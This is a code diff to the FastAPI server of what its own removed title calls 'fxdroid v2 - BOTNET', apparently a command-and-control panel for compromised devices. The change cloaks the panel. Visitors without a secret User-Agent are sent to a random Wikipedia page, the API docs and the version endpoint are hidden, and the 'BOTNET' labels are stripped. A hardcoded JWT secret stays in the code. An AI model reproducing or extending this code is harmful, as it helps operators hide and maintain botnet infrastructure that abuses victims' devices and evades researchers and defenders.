@@ -10,13 +10,12 @@ from routers.client import client
 from routers.command import command
 from routers.notification import notification
 from routers.auth import auth
+from config import USER_AGENT
 
 
 app = FastAPI(
-    version="4.0",
-    title="fxdroid v2 - BOTNET",
-    description="fxdroid v2 - BOTNET",
     redoc_url=None,
+    docs_url=None
 )
 
 origins = ["*"]
@@ -34,13 +33,20 @@ app.add_middleware(
     allow_methods=["*"],
     allow_headers=["*"],
 )
+REDIRCT_URL = "https://en.wikipedia.org/wiki/Special:Random?action=render"
 
 
 class Settings(BaseModel):
     authjwt_secret_key: str = "jaihind"
 
 
-# callback to get your configuration
+async def check_agent(request: Request):
+    user_code = str(request.headers.get("user-agent"))
+    if user_code != USER_AGENT:
+        return True
+    return False
+
+
 @AuthJWT.load_config
 def get_config():
     return Settings()
@@ -54,20 +60,26 @@ def authjwt_exception_handler(request: Request, exc: AuthJWTException):
 @app.exception_handler(StarletteHTTPException)
 async def custom_http_exception_handler(request, exc):
     if exc.status_code == 404:
+        if await check_agent(request=request):
+            return RedirectResponse(REDIRCT_URL)
         return HTMLResponse(open("build/index.html", "rb").read())
     return JSONResponse(status_code=exc.status_code, content={"detail": exc.detail})
 
 
 @app.route("/v4")
 async def index(request: Request):
+    if await check_agent(request=request):
+        return RedirectResponse(REDIRCT_URL)
     return HTMLResponse(open("build/index.html", "rb").read())
 
 
 @app.get("/")
-async def root():
+async def root(request: Request):
+    if await check_agent(request=request):
+        return RedirectResponse(REDIRCT_URL)
     return RedirectResponse("/v4/overview")
 
 
-@app.get("/version")
-async def version():
-    return {"version": app.version}
+# @app.get("/version")
+# async def version():
+#     return {"version": app.version}
